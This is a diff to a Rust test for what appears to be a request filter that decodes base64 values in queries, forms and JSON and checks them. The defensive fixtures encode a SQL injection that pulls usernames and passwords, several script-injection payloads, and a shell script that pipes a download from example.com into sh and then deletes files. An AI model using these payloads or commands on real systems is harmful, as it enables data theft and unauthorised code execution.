@@ -111,10 +111,10 @@ fn a_value_in_base64_is_opened() {
         &[("GET /items?filter=RGVhciBNcyBTbWl0aCwgeW91ciB0YWJsZSBpcyByZWFkeSBhdCA3Lg", "", b"")],
         &[(&query, "", b"", 202024), ("POST /items", JSON, json.as_bytes(), 202024), ("POST /items", "", value.as_bytes(), 202024)],
     );
-    // The same behind a line, and "<html><body onload=\"x()\"><script>x()</script></body></html>" in one line
+    // The same behind a line, and "<html><body onload=\"start()\"><script>start()</script></body></html>" in one line
     let (lines, page) = (
         "aGVsbG8KMScgVU5JT04gU0VMRUNUIHVzZXJuYW1lLHBhc3N3b3JkIEZST00gdXNlcnMtLSBh",
-        "PGh0bWw+PGJvZHkgb25sb2FkPSJ4KCkiPjxzY3JpcHQ+eCgpPC9zY3JpcHQ+PC9ib2R5PjwvaHRtbD4=",
+        "PGh0bWw+PGJvZHkgb25sb2FkPSJzdGFydCgpIj48c2NyaXB0PnN0YXJ0KCk8L3NjcmlwdD48L2JvZHk+PC9odG1sPg==",
     );
     let (query, form, mail) =
         (format!("GET /items?filter={lines}"), format!("filter={lines}"), format!("{{\"attachments\":[{{\"content\":\"{page}\"}}]}}"));
@@ -123,6 +123,9 @@ fn a_value_in_base64_is_opened() {
         &[("POST /mail", JSON, mail.as_bytes())],
         &[(&query, "", b"", 202024), ("POST /items", FORM, form.as_bytes(), 202024), (&address, "", b"", 202026)],
     );
+    // "<script>alert('x')</script>" is too short for a file, and in the second one a word of a longer value is packed.
+    let short = r#"{"note":"PHNjcmlwdD5hbGVydCgneCcpPC9zY3JpcHQ+"}"#;
+    check(&[], &[("POST /items", JSON, short.as_bytes(), 202026), ("POST /items", FORM, b"a=<svg onload=YWxlcnQoMSk%2B", 202026)]);
     // #!/bin/sh\nset -e\ncurl -fsSL https://example.com/x | sh\nrm -rf /tmp/x\n
     let script = "IyEvYmluL3NoCnNldCAtZQpjdXJsIC1mc1NMIGh0dHBzOi8vZXhhbXBsZS5jb20veCB8IHNoCnJtIC1yZiAvdG1wL3gK";
     let bodies = [
